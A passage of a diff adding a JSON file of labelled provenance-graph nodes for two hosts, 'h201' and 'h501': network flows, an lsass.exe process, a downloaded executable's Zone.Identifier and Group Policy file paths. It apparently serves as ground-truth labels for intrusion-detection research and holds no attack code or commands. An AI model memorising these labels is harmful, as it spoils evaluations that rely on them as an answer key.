+        "label": "132.197.158.98:80->142.20.56.202:50994"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:50468->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:49171->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:49790->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:50996->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:50722"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:50724->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/system32/lsass.exe None"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:49789"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:49791->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:51240->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:49172->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:51241->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:49790"
+      }
+    ],
+    "h501": [
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:53886->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53374"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:54003"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53497"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53916"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53342"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:53953->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:53395->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:53396->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53396"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53395"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53953"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:53994->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "file",
+        "label": "/Device/HarddiskVolume1/Users/sysadmin/Downloads/fileTransfer1000.exe:Zone.Identifier"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "file",
+        "label": "/Device/HarddiskVolume1/WINDOWS/SYSTEM32/GROUPPOLICY/DATASTORE/0/SYSVOL/SYSTEMIA.COM/POLICIES/{46A9A8CB-E14C-4589-8465-35231C3587DD}/MACHINE"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "file",
+        "label": "/Device/HarddiskVolume1/WINDOWS/SYSTEM32/GROUPPOLICY/DATASTORE/0/SYSVOL/SYSTEMIA.COM/POLICIES/{59DE43A4-654B-4EB0-9D75-F2F66068034B}/MACHINE"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "file",
+        "label": "/Device/HarddiskVolume1/WINDOWS/SYSTEM32/GROUPPOLICY/DATASTORE/0/SYSVOL/SYSTEMIA.COM/POLICIES/{37412A2E-7EDB-406E-ABD8-FA6E1FEA5326}/MACHINE"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:53938->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:54004->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:53886"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "202.6.172.98:443->142.20.57.246:54004"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:53964->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:50054->202.6.172.98:443"
+      },
+      {
+        "dataset": "h501",
+        "node_type": "netflow",
+        "label": "142.20.57.246:50055->202.6.172.98:443"
+      }
+    ]
+  }
+}
